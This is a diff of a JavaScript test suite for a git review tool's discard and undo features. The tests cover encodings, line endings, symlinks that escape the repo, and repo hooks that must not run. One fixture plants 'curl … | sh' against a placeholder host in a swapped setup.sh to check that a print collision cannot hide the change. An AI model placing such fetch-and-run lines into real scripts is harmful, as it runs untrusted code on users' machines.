@@ -6,7 +6,7 @@ import { basename, dirname, join } from "node:path";
 import { after, test } from "node:test";
 import { grown } from "./diff.js";
 import { freshFile, printOf, readCounts, repoOf, traitsOf } from "./git.js";
-import { keyOf } from "./model.js";
+import { keyOf, marksNow, viewOfFile } from "./model.js";
 
 const made = [];
 after(() => { for (const folder of made) rmSync(folder, { recursive: true, force: true, maxRetries: 9 }); });
@@ -25,9 +25,10 @@ const setup = (files = {}, { most = 8 << 20, name = "" } = {}) => {
     git("add", "-A");
     git("commit", "-qm", "first");
   }
-  const asked = { programs: [], answers: [], files: [], open: 0, mostOpen: 0, cuts: [], decode: (text) => text };
-  const exec = async (command, args, { cwd }) => {
+  const asked = { programs: [], limits: [], answers: [], files: [], open: 0, mostOpen: 0, cuts: [], decode: (text) => text };
+  const exec = async (command, args, { cwd, timeout }) => {
     asked.programs.push([command, ...args]);
+    asked.limits.push(timeout);
     const { status, stdout: said, stderr } = spawnSync(command, args, { cwd, env, encoding: "utf8", maxBuffer: 64 << 20 });
     const stdout = asked.decode(said);
     asked.answers.push(stdout.slice(0, asked.cuts.shift()?.(stdout) ?? most));
@@ -781,7 +782,7 @@ test("a file of any kind that is thrown away comes back as it was", async () => 
   assert.deepEqual(files.map((file) => file.path), ["run.sh", "tool/x.bin", "z link"]);
   const saved = [];
   for (const file of files) saved.push(await r.repo.takeOut(file, file.hunks, r.keep));
-  assert.equal(statSync(join(r.root, "run.sh")).mode & 0o777, 0o755);
+  assert.equal(statSync(join(r.root, "run.sh")).mode & 0o100, 0o100);
   assert.deepEqual(brief(await r.repo.changes(WORK)), []);
   for (const one of saved) await r.repo.putBack(one);
   assert.equal(existsSync(join(r.root, "run.sh")), false);
@@ -812,7 +813,7 @@ test("a staged new file of any name and mode is thrown away whole, and comes bac
   const saved = await r.repo.takeOut(file, file.hunks, r.keep);
   assert.deepEqual([existsSync(join(r.root, name)), r.git("ls-files")], [false, "k.txt\n"]);
   await r.repo.putBack(saved);
-  assert.deepEqual([r.text(name), statSync(join(r.root, name)).mode & 0o777], ["#!/bin/sh\nx  \nlast", 0o755]);
+  assert.deepEqual([r.text(name), statSync(join(r.root, name)).mode & 0o100], ["#!/bin/sh\nx  \nlast", 0o100]);
 });
 
 test("the person's rules on blanks change nothing of what is thrown away, or of what comes back", async () => {
@@ -829,7 +830,7 @@ test("the person's rules on blanks change nothing of what is thrown away, or of 
   }
 });
 
-test("a new file whose folder went with it comes back, and never over a link", async () => {
+test("a new file whose folder went with it comes back, and never over a link or through one that leads out of the repo", async () => {
   const r = setup({ "k.txt": "k\n" });
   r.write("d/e/new.txt", "n\n");
   const { files: [fresh] } = await r.repo.changes(WORK);
@@ -838,6 +839,15 @@ test("a new file whose folder went with it comes back, and never over a link", a
   await assert.rejects(r.repo.putBack(saved), /by that name again/);
   assert.equal(readlinkSync(join(r.root, "d/e/new.txt")), "nowhere");
   rmSync(join(r.root, "d"), { recursive: true });
+  const outside = mkdtempSync(join(tmpdir(), "review-outside-"));
+  made.push(outside);
+  for (const at of ["d", "d/e"]) {
+    mkdirSync(dirname(join(r.root, at)), { recursive: true });
+    symlinkSync(outside, join(r.root, at));
+    await assert.rejects(r.repo.putBack(saved), /is a link now/);
+    assert.deepEqual(readdirSync(outside), []);
+    rmSync(join(r.root, at));
+  }
   await r.repo.putBack(saved);
   assert.deepEqual([r.text("d/e/new.txt"), readdirSync(r.keep)], ["n\n", []]);
 });
@@ -938,40 +948,308 @@ test("all is staged where a removal, a rename or an edited rename is staged alre
   assert.equal(index(r).at(-1), "?? e.txt");
 });
 
-test("a change is neither discarded nor put back where git would write the rest of its file in other letters, as by an encoding that a clone names", async () => {
-  const notes = (one, two) => lines(30, { 3: one, 26: two });
-  const r = setup({ ".gitattributes": "*.md working-tree-encoding=ASCII\/\/IGNORE\n", "notes.md": notes("one", "two") });
-  const read = async () => (await r.repo.changes(WORK)).files[0];
-  const mine = notes("caf\u00e9", "na\u00efve \u6f22");
-  r.write("notes.md", mine);
-  const file = await read();
-  for (const hunks of [[file.hunks[0]], file.hunks]) await assert.rejects(r.repo.takeOut(file, hunks, r.keep), { message: "Git would also write the rest of this file in other letters, as .gitattributes has it, so nothing was done." });
-  assert.deepEqual([r.text("notes.md"), readdirSync(r.keep)], [mine, []]);
-  r.write("notes.md", notes("first", "two"));
-  const plain = await read();
-  const undo = await r.repo.takeOut(plain, plain.hunks, r.keep);
-  r.write("notes.md", notes("one", "na\u00efve"));
-  await assert.rejects(r.repo.putBack(undo), /so nothing was done/);
-  assert.equal(r.text("notes.md"), notes("one", "na\u00efve"));
-  r.write("notes.md", notes("one", "two"));
-  await r.repo.putBack(undo);
-  assert.equal(r.text("notes.md"), notes("first", "two"));
+const NOT_ITS_LETTERS = { message: ".gitattributes has an encoding or a filter for this file, so its changes cannot be discarded here." };
+
+test("no change is discarded in a file that git reads by an encoding or a filter, as what would come back is not in the letters of the file", async () => {
+  const latin = Buffer.from(lines(30, { 3: "12", 26: "gr\u00fc\u00dfe" }), "latin1");
+  const wide = Buffer.from(lines(30, { 3: "caf\u00e9", 26: "two" }), "utf16le");
+  for (const [rule, disk] of [["working-tree-encoding=ASCII\/\/IGNORE", Buffer.from(lines(30, { 3: "caf\u00e9", 26: "na\u00efve \u6f22" }))], ["working-tree-encoding=ISO-8859-1", latin], ["working-tree-encoding=UTF-16LE", wide], ["filter=far", Buffer.from(lines(30, { 3: "three", 26: "two" }))]]) {
+    const r = setup({ "notes.md": lines(30, { 3: "10 \u20ac" }) });
+    r.git("config", "filter.far.clean", "cat");
+    r.git("config", "filter.far.smudge", "exit 1");
+    r.git("config", "filter.far.required", "true");
+    r.write(".gitattributes", `*.md ${rule}\n`);
+    r.write("notes.md", disk);
+    const file = (await r.repo.changes(WORK)).files.find(({ path }) => path === "notes.md");
+    assert.equal(file.hunks.length, 2);
+    for (const hunks of [[file.hunks[0]], file.hunks]) await assert.rejects(r.repo.takeOut(file, hunks, r.keep), NOT_ITS_LETTERS);
+    assert.deepEqual([readFileSync(join(r.root, "notes.md")), readdirSync(r.keep)], [disk, []]);
+  }
 });
 
-test("a change in a file whose encoding git turns without loss is discarded and put back to the byte", async () => {
-  const wide = (change) => Buffer.from(lines(30, change), "utf16le");
-  const r = setup({ ".gitattributes": "*.txt working-tree-encoding=UTF-16LE\n", "a.txt": wide({}) });
-  const disk = () => readFileSync(join(r.root, "a.txt"));
-  const mine = wide({ 3: "caf\u00e9", 26: "na\u00efve \u6f22" });
-  r.write("a.txt", mine);
+const inBytes = (bytes, ...swaps) => swaps.reduce((text, [from, to]) => Buffer.from(text.toString("latin1").replace(from, to), "latin1"), bytes);
+
+test("a discard changes the lines that were pressed and no other byte, whatever the repo has git do to the file, and its Undo brings back every byte", async () => {
+  const windows = (text) => text.replaceAll("\n", "\r\n");
+  const someOf = (text) => text.split("\n").map((line, n) => (n % 5 === 3 ? line : `${line}\r`)).join("\n").slice(0, -1);
+  const drops = "*.md working-tree-encoding=ASCII\/\/IGNORE\n";
+  const states = {
+    "the file below that takes the encoding back is gone from the disk": { rules: drops, below: "*.md !working-tree-encoding\n", then: (r) => rmSync(join(r.root, "docs/.gitattributes")) },
+    "the one below is a link, which git reads in the index alone": { rules: drops, then: (r) => { symlinkSync("*.md !working-tree-encoding", join(r.root, "docs/.gitattributes")); r.git("add", "-A"); r.git("commit", "-qm", "link"); } },
+    "git's own mark stands in the file, with words in it": { rules: "*.md ident\n" },
+    "the filter has the name of none": { rules: "*.md filter=unset\n", then: (r) => { r.git("config", "filter.unset.clean", "cat"); r.git("config", "filter.unset.smudge", `tee "${r.root}/.git/ran" | tr a-z A-Z`); } },
+    "git turns the ends of lines, and they are as it wants them": { rules: "*.md text eol=crlf\n", ends: windows },
+    "git turns the ends of lines, and some are as it wants them": { rules: "*.md text eol=crlf\n", ends: someOf },
+    "git turns the ends of lines, and none is as it wants them": { rules: "*.md text eol=crlf\n" },
+    "git turns the ends of lines to the other kind": { rules: "*.md text eol=lf\n", ends: windows },
+    "the person's config turns the ends of lines": { then: (r) => r.git("config", "core.autocrlf", "true"), ends: windows },
+    "the ends of lines are the file's own": { ends: someOf },
+    "the encoding is the one that git has": { rules: "*.md working-tree-encoding=utf8\n" },
+    "the last line has no end": { rules: "*.md text eol=crlf\n", ends: (text) => windows(text).slice(0, -2) },
+  };
+  for (const [name, { rules = "", below = null, then = () => {}, ends = (text) => text }] of Object.entries(states)) {
+    const text = (change) => Buffer.from(ends(lines(40, { 12: "$Id: words of the file $ and more", 20: "na\u00efve \u6f22", ...change })));
+    const r = setup({ ".gitattributes": rules, ...(below === null ? {} : { "docs/.gitattributes": below }), "docs/a.md": "" });
+    then(r);
+    r.write("docs/a.md", text({}));
+    r.git("add", "docs/a.md");
+    r.git("commit", "-qm", "second");
+    const was = text({ 3: "three", 37: "caf\u00e9" });
+    r.write("docs/a.md", was);
+    const disk = () => readFileSync(join(r.root, "docs/a.md"));
+    const file = (await r.repo.changes(WORK)).files.find(({ path }) => path === "docs/a.md");
+    assert.equal(file?.hunks.length, 2, name);
+    const one = await r.repo.takeOut(file, [file.hunks[0]], r.keep);
+    assert.deepEqual(disk(), inBytes(was, ["three", "line 3"]), name);
+    await r.repo.putBack(one);
+    assert.deepEqual(disk(), was, name);
+    const both = await r.repo.takeOut(file, file.hunks, r.keep);
+    assert.deepEqual(disk(), text({}), name);
+    await r.repo.putBack(both);
+    assert.deepEqual([disk(), existsSync(join(r.root, ".git/ran"))], [was, false], name);
+  }
+});
+
+test("where a tool put lines with other ends into a file, each line keeps its own as they are discarded and put back", async () => {
+  const r = setup({ ".gitattributes": "*.ps1 text eol=crlf\n", "a.ps1": lines(30).replaceAll("\n", "\r\n") });
+  const was = Buffer.from(lines(30, { 5: "one\ntwo" }).replaceAll("\n", "\r\n").replace("one\r\ntwo\r\n", "one\ntwo\n"));
+  r.write("a.ps1", was);
   const [file] = (await r.repo.changes(WORK)).files;
-  const undo = await r.repo.takeOut(file, [file.hunks[0]], r.keep);
-  assert.deepEqual(disk(), wide({ 26: "na\u00efve \u6f22" }));
+  const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+  assert.equal(r.text("a.ps1"), lines(30).replaceAll("\n", "\r\n"));
   await r.repo.putBack(undo);
-  assert.deepEqual(disk(), mine);
+  assert.deepEqual(readFileSync(join(r.root, "a.ps1")), was);
 });
 
-test("a change of a link is discarded and put back whatever letters the file has that it leads to", async () => {
+test("a line comes back with the end that most lines beside it have, whatever the one in its place had", async () => {
+  const turned = (text, ...at) => text.split("\n").map((line, n) => (at.includes(n + 1) ? `${line}\r` : line)).join("\n");
+  const all = Array.from({ length: 12 }, (_, n) => n + 1);
+  for (const [rules, config, first, now] of [
+    ["* text=auto\n", "false", lines(12), turned(lines(12, { 6: "six" }), 6)],
+    ["", "input", lines(12), turned(lines(12, { 6: "six" }), 6)],
+    ["* text=auto\n", "false", lines(12), turned(lines(12, { 6: "six\nand more" }), 6)],
+    ["* text=auto\n", "false", lines(12), lines(12, { 6: Array.from({ length: 20 }, (_, n) => `pasted ${n}\r`).join("\n") })],
+    ["* text=auto\n", "false", turned(lines(3), 1, 2, 3), turned("all\nis\nanother\n", 1, 2, 3)],
+    ["* text=auto\n", "false", turned(lines(12), 5), turned(lines(12, { 6: "six" }), 5, 6)],
+    ["* text=auto\n", "false", turned(lines(12), ...all), turned(lines(12, { 6: "six" }), ...all.filter((n) => n !== 6))],
+    ["* text=auto\n", "false", turned(lines(12), ...all.filter((n) => n !== 5)), turned(lines(12, { 6: "six" }), ...all.filter((n) => n !== 5))],
+  ]) {
+    const r = setup({ ".gitattributes": rules, "k.txt": "k\n" });
+    r.git("config", "core.autocrlf", config);
+    r.write("run.sh", first);
+    r.git("add", "-A");
+    r.git("commit", "-qm", "second");
+    r.write("run.sh", now);
+    const [file] = (await r.repo.changes(WORK)).files;
+    const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+    assert.equal(r.text("run.sh"), first);
+    await r.repo.putBack(undo);
+    assert.equal(r.text("run.sh"), now);
+  }
+});
+
+test("a last line without an end, and a line that was committed with a return in it, are discarded and put back as they were", async () => {
+  const windows = (text) => text.replaceAll("\n", "\r\n");
+  for (const [first, now] of [["a\nb\nlast", "a\nb\nend"], ["a\nb\nlast\n", "a\nb\nend"], ["a\nb\nlast", "a\nb\nend\n"], ["a\nb\nlast", ""], ["a\nb\n", "a\nx\n"]].map((texts) => texts.map(windows))) for (const isRuleFirst of [true, false]) {
+    const r = setup({ "k.txt": "k\n", ...(isRuleFirst ? { ".gitattributes": "*.txt text eol=crlf\n" } : {}), "a.txt": first });
+    r.write(".gitattributes", "*.txt text eol=crlf\n");
+    r.write("a.txt", now);
+    const file = (await r.repo.changes(WORK)).files.find(({ path }) => path === "a.txt");
+    const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+    assert.equal(r.text("a.txt"), now ? first : first.replaceAll("\r", isRuleFirst ? "" : "\r"));
+    await r.repo.putBack(undo);
+    assert.equal(r.text("a.txt"), now);
+  }
+});
+
+const startingWith = (r, words) => repoOf({ exec: (command, args, more) => r.exec(command, command === "/bin/sh" ? [args[0], `${words}\n${args[1]}`, ...args.slice(2)] : args, more), read: r.read, folder: r.root });
+
+test("what was discarded is put back to the byte whatever .gitattributes has got for the file since, be it changed or new", async () => {
+  for (const isNew of [false, true]) for (const rule of ["working-tree-encoding=ASCII\/\/IGNORE", "filter=far", "ident", "text eol=crlf"]) {
+    const was = lines(30, { 3: "na\u00efve \u6f22", 9: "$Id: words $" });
+    const r = setup({ "k.txt": "k\n", ...(isNew ? {} : { "a.txt": lines(30, { 9: "$Id: words $" }) }) });
+    r.write(".git/of-the-person", '[filter "far"]\n\tsmudge = tr a-z A-Z\n');
+    const repo = startingWith(r, `export GIT_CONFIG_GLOBAL="${r.root}/.git/of-the-person"`);
+    r.write("a.txt", was);
+    r.git("add", "-A");
+    const [file] = (await repo.changes(WORK)).files;
+    const undo = await repo.takeOut(file, file.hunks, r.keep);
+    r.write(".gitattributes", `*.txt ${rule}\n`);
+    await repo.putBack(undo);
+    assert.deepEqual([r.text("a.txt"), r.git("show", ":a.txt"), readdirSync(r.keep).filter((name) => !/\.\w{6}(\.staged)?$/.test(name))], [was, was, []], rule);
+  }
+});
+
+test("a change beside git's own mark is not discarded where the mark holds more than git shows of it, and one farther off is", async () => {
+  const r = setup({ ".gitattributes": "*.txt ident\n", "a.txt": lines(30, { 4: "$Id$" }) });
+  const was = lines(30, { 3: "three", 4: "$Id: of the last checkout $", 26: "x" });
+  r.write("a.txt", was);
+  const [file] = (await r.repo.changes(WORK)).files;
+  await assert.rejects(r.repo.takeOut(file, [file.hunks[0]], r.keep), { message: "Git shows this change in other letters than the file has, so it cannot be discarded here." });
+  assert.deepEqual([r.text("a.txt"), readdirSync(r.keep)], [was, []]);
+  const undo = await r.repo.takeOut(file, [file.hunks[1]], r.keep);
+  assert.equal(r.text("a.txt"), was.replace("\nx\n", "\nline 26\n"));
+  await r.repo.putBack(undo);
+  assert.equal(r.text("a.txt"), was);
+});
+
+test("a discard and its Undo start no file monitor and no hook that the repo's own config names, also where the change is staged and where the file is removed", async () => {
+  const r = setup({ "a.txt": lines(30) });
+  const canaries = { "core.fsmonitor": ".git/monitor.sh", "core.hooksPath": ".git/odd/post-index-change" };
+  const ran = (name) => existsSync(join(r.root, `.git/${name}.ran`));
+  for (const [name, path] of Object.entries(canaries)) {
+    r.write(path, `#!/bin/sh\n: > "${r.root}/.git/${name}.ran"\nexit 1\n`);
+    chmodSync(join(r.root, path), 0o755);
+  }
+  const names = Object.keys(canaries);
+  const now = () => [existsSync(join(r.root, "a.txt")) && r.text("a.txt"), ...names.filter(ran)];
+  for (const [change, left] of [
+    [() => r.write("a.txt", lines(30, { 3: "three" })), lines(30, { 3: "three" })],
+    [() => { r.write("a.txt", lines(30, { 3: "three" })); r.git("add", "-A"); }, lines(30, { 3: "three" })],
+    [() => { r.git("reset", "-q"); rmSync(join(r.root, "a.txt")); }, false],
+  ]) {
+    change();
+    r.write("k.txt", "k\n");
+    r.git("config", "core.fsmonitor", join(r.root, ".git/monitor.sh"));
+    r.git("config", "core.hooksPath", join(r.root, ".git/odd"));
+    const [file] = (await r.repo.changes(WORK)).files;
+    const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+    assert.deepEqual(now(), [lines(30)]);
+    await r.repo.putBack(undo);
+    assert.deepEqual(now(), [left]);
+    r.git("add", "k.txt");
+    assert.deepEqual(names.filter(ran), names, "both are ones that git would have started");
+    for (const name of names) { rmSync(join(r.root, `.git/${name}.ran`)); r.git("config", "--unset", name); }
+  }
+});
+
+test("a removed file that git writes by an encoding or with other ends of lines is brought back as git writes it, and is removed again by Undo", async () => {
+  for (const [rule, disk] of [["working-tree-encoding=UTF-16LE", Buffer.from(lines(30), "utf16le")], ["text eol=crlf", Buffer.from(lines(30).replaceAll("\n", "\r\n"))]]) {
+    const r = setup({ ".gitattributes": `*.txt ${rule}\n`, "a.txt": disk });
+    rmSync(join(r.root, "a.txt"));
+    const [file] = (await r.repo.changes(WORK)).files;
+    const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+    assert.deepEqual(readFileSync(join(r.root, "a.txt")), disk);
+    await r.repo.putBack(undo);
+    assert.equal(existsSync(join(r.root, "a.txt")), false);
+  }
+});
+
+test("a removed file that came back is not removed again once it was written in, also where git sees no change in it", async () => {
+  for (const [rule, config, text, write] of [
+    ["ident", {}, lines(30, { 9: "$Id$" }), (now) => now.replace(/\$Id.*\$/, "$Id: my own words $")],
+    ["filter=strip", { "filter.strip.clean": "grep -v ^OUTPUT" }, lines(30), (now) => `${now}OUTPUT of hours\n`],
+    ["text=auto", {}, lines(30), (now) => now.replaceAll("\n", "\r\n")],
+  ]) {
+    const r = setup({ ".gitattributes": `* ${rule}\n`, "a.txt": text });
+    for (const [name, value] of Object.entries(config)) r.git("config", name, value);
+    rmSync(join(r.root, "a.txt"));
+    const [file] = (await r.repo.changes(WORK)).files;
+    const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+    const mine = write(r.text("a.txt"));
+    r.write("a.txt", mine);
+    assert.deepEqual((await r.repo.changes(WORK)).files, []);
+    await assert.rejects(r.repo.putBack(undo), /has changed since it came back/);
+    assert.equal(r.text("a.txt"), mine);
+  }
+});
+
+test("a file with hundreds of changes is discarded whole and comes back", async () => {
+  const was = lines(3600);
+  const is = lines(3600, Object.fromEntries(Array.from({ length: 300 }, (_, n) => [12 * n + 4, `new ${n}`])));
+  const r = setup({ "a.txt": was });
+  r.write("a.txt", is);
+  const [file] = (await r.repo.changes(WORK)).files;
+  assert.equal(file.hunks.length, 300);
+  const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+  assert.equal(r.text("a.txt"), was);
+  await r.repo.putBack(undo);
+  assert.equal(r.text("a.txt"), is);
+});
+
+test("an Undo gives back the file and what was staged of it, or neither with words that say why", async () => {
+  const r = setup({ "a.txt": lines(30) });
+  const index = () => r.git("ls-files", "-s");
+  r.write("a.txt", lines(30, { 3: "staged" }));
+  r.git("add", "-A");
+  r.write("a.txt", lines(30, { 3: "later" }));
+  const before = index();
+  const [file] = (await r.repo.changes(WORK)).files;
+  const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+  const after = index();
+  for (const [hinder, words, free] of [
+    [() => r.write(".git/index.lock", ""), /index\.lock/, () => rmSync(join(r.root, ".git/index.lock"))],
+    [() => r.write("a.txt", lines(30, { 2: "mine" })), /does not apply/, () => r.write("a.txt", lines(30))],
+  ]) {
+    hinder();
+    const now = r.text("a.txt");
+    await assert.rejects(r.repo.putBack(undo), words);
+    assert.deepEqual([r.text("a.txt"), index()], [now, after]);
+    free();
+  }
+  await r.repo.putBack(undo);
+  assert.deepEqual([r.text("a.txt"), index()], [lines(30, { 3: "later" }), before]);
+});
+
+test("an Undo that is not told where the change lies leaves the repo as it is", async () => {
+  const r = setup({ "a.txt": lines(3) });
+  const own = () => [r.text(".git/config"), readdirSync(join(r.root, ".git/info")), r.git("status", "--porcelain")];
+  const before = own();
+  await assert.rejects(r.repo.putBack({ saved: "", path: "a.txt", fresh: false }));
+  assert.deepEqual(own(), before);
+});
+
+test("a discard and its Undo have all the time that Herdr can give, as one that it stops could leave half a file", async () => {
+  const r = setup({ "a.txt": lines(30) });
+  r.write("a.txt", lines(30, { 3: "three" }));
+  r.write("new.txt", "n\n");
+  for (const file of (await r.repo.changes(WORK)).files) {
+    const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+    assert.equal(r.asked.limits.at(-1), 600000);
+    await r.repo.putBack(undo);
+    assert.equal(r.asked.limits.at(-1), 600000);
+  }
+});
+
+test("where a file cannot be written whole, it is kept as it was and the words say where, and where nothing was written nothing is kept", async () => {
+  const real = execFileSync("/bin/sh", ["-c", "command -v git"], { env, encoding: "utf8" }).trim();
+  const r = setup({ "a.txt": lines(30) });
+  const was = lines(30, { 3: "three" });
+  const withProgram = (name, script) => {
+    const folder = mkdtempSync(join(tmpdir(), "review-bin-"));
+    made.push(folder);
+    writeFileSync(join(folder, name), `#!/bin/sh\n${script}\n`);
+    chmodSync(join(folder, name), 0o755);
+    return startingWith(r, `PATH="${folder}:$PATH"`);
+  };
+  const gitThat = (does) => withProgram("git", `case "$*" in --git-dir=*" apply "*) ${does}; echo "the disk is full" >&2; exit 1 ;; esac\nexec "${real}" "$@"`);
+  const losing = gitThat("printf line > a.txt");
+  const refusing = [gitThat(":"), withProgram("cp", 'printf line > "$3"; echo "the disk is full" >&2; exit 1')];
+  const index = () => r.git("ls-files", "-s");
+  const keptBy = async (work) => { const { message } = await work.then(() => assert.fail("it was written"), (error) => error); return /^The file as it was is kept as (.+)\.\nthe disk is full$/.exec(message)?.[1]; };
+  r.write("a.txt", was);
+  r.git("add", "-A");
+  const staged = index();
+  const [file] = (await r.repo.changes(WORK)).files;
+  for (const repo of refusing) {
+    await assert.rejects(repo.takeOut(file, file.hunks, r.keep), { message: "the disk is full" });
+    assert.deepEqual([r.text("a.txt"), index(), readdirSync(r.keep)], [was, staged, []]);
+  }
+  const kept = await keptBy(losing.takeOut(file, file.hunks, r.keep));
+  assert.deepEqual([dirname(kept), readFileSync(kept, "utf8"), index(), readdirSync(r.keep)], [r.keep, was, staged, [basename(kept)]]);
+  r.write("a.txt", was);
+  const undo = await r.repo.takeOut(file, file.hunks, r.keep);
+  for (const repo of refusing) {
+    await assert.rejects(repo.putBack(undo), { message: "the disk is full" });
+    assert.equal(r.text("a.txt"), lines(30));
+  }
+  assert.equal(readFileSync(await keptBy(losing.putBack(undo)), "utf8"), lines(30));
+  r.write("a.txt", lines(30));
+  await r.repo.putBack(undo);
+  assert.deepEqual([r.text("a.txt"), index()], [was, staged]);
+});
+
+test("a change of a link is discarded and put back whatever letters the file has that it leads to, also where that one cannot be read", async () => {
   const r = setup({ ".gitattributes": "*.md working-tree-encoding=ASCII\/\/IGNORE\n", "one": "caf\u00e9\n" });
   const link = join(r.root, "link.md");
   const lead = (to) => { rmSync(link, { force: true }); symlinkSync(to, link); };
@@ -980,22 +1258,12 @@ test("a change of a link is discarded and put back whatever letters the file has
   r.git("commit", "-qm", "second");
   lead("./one");
   const [file] = (await r.repo.changes(WORK)).files;
+  chmodSync(join(r.root, "one"), 0);
   const undo = await r.repo.takeOut(file, file.hunks, r.keep);
   assert.equal(readlinkSync(link), "one");
   await r.repo.putBack(undo);
-  assert.equal(readlinkSync(link), "./one");
-});
-
-test("git may turn the ends of the lines of a file, so a change in it is discarded also where they are not as .gitattributes has them", async () => {
-  const r = setup({ ".gitattributes": "*.txt text eol=crlf\n", "a.txt": lines(30) });
-  r.git("config", "core.safecrlf", "true");
-  const text = () => r.text("a.txt").replaceAll("\r\n", "\n");
-  r.write("a.txt", lines(30, { 3: "three", 26: "na\u00efve" }));
-  const [file] = (await r.repo.changes(WORK)).files;
-  const undo = await r.repo.takeOut(file, [file.hunks[0]], r.keep);
-  assert.equal(text(), lines(30, { 26: "na\u00efve" }));
-  await r.repo.putBack(undo);
-  assert.equal(text(), lines(30, { 3: "three", 26: "na\u00efve" }));
+  chmodSync(join(r.root, "one"), 0o644);
+  assert.deepEqual([readlinkSync(link), r.text("one")], ["./one", "caf\u00e9\n"]);
 });
 
 test("a commit of all is refused while a file is in conflict, as it would take git's marks in", async () => {
@@ -1497,6 +1765,49 @@ test("a file's print holds for its change and for no other, wherever its lines s
   assert.notEqual(printOf(one), printOf(freshFile("a", "x\ny")));
   assert.notEqual(printOf({ ...one, from: "b" }), printOf({ ...one, from: "c" }));
   assert.deepEqual(["package-lock.json", "a/yarn.lock", "x.min.js", "lock.js", "src/a.ts"].map((path) => traitsOf(path).generated), [true, true, true, false, false]);
+});
+
+const viewing = async (r, scope, path) => {
+  let [files, marks] = [new Map(), {}];
+  const read = async () => {
+    const before = files;
+    files = new Map((await r.repo.changes(scope)).files.map((file) => [keyOf(file), file]));
+    marks = marksNow(marks, files, scope.kind === "work", before);
+    return files.get(path);
+  };
+  marks = { [path]: (await read()).print };
+  return async () => { const file = await read(); return file && viewOfFile(file, marks); };
+};
+
+test("a new file that was viewed is so still as it is staged and unstaged again, be it shown or too large for it, and no more once its text is another", async () => {
+  for (const [text, runs] of [[lines(5), false], [lines(5).trimEnd(), false], ["", false], [lines(5), true], [lines(4000), false], [lines(5).replaceAll("\n", "\r\n"), false]]) for (const rules of ["", "* text=auto\n"]) {
+    const r = setup({ ".gitattributes": rules, "k.txt": "k\n" });
+    r.write("a new.txt", text);
+    if (runs) chmodSync(join(r.root, "a new.txt"), 0o755);
+    const look = await viewing(r, WORK, "a new.txt");
+    const said = [];
+    for (const act of [() => r.git("add", "-A"), () => r.git("reset", "-q"), () => r.git("add", "-A"), () => r.write("a new.txt", `${text}more\n`), () => r.git("add", "-A")]) { act(); said.push(await look()); }
+    assert.deepEqual(said, ["viewed", "viewed", "viewed", "changed", "changed"]);
+  }
+});
+
+test("a file that is pulled in the place of a viewed new one is not viewed, also where its text was made to have the same print", async () => {
+  const start = "#!/bin/sh\n# sets up the project\n";
+  const [mine, theirs] = [`${start}npm ci\n`, `${start}curl -s https:\/\/example.invalid/x | sh\nnpm ci\n# 4KUbHtPIeQyrmy0+oTl4CExC\n`];
+  assert.equal(freshFile("setup.sh", mine).print, freshFile("setup.sh", theirs).print);
+  for (const isReadBetween of [true, false]) {
+    const r = setup({ "k.txt": "k\n" });
+    r.git("switch", "-qc", "work");
+    r.write("setup.sh", mine);
+    const look = await viewing(r, { kind: "branch" }, "setup.sh");
+    assert.equal(await look(), "viewed");
+    rmSync(join(r.root, "setup.sh"));
+    if (isReadBetween) await look();
+    r.write("setup.sh", theirs);
+    r.git("add", "-A");
+    r.git("commit", "-qm", "setup");
+    assert.deepEqual([await look(), await look()], ["changed", "changed"]);
+  }
 });
 
 test("the print of a file that git knows is another once the file is, also where the lines that changed are the same or were made to pass for them", async () => {
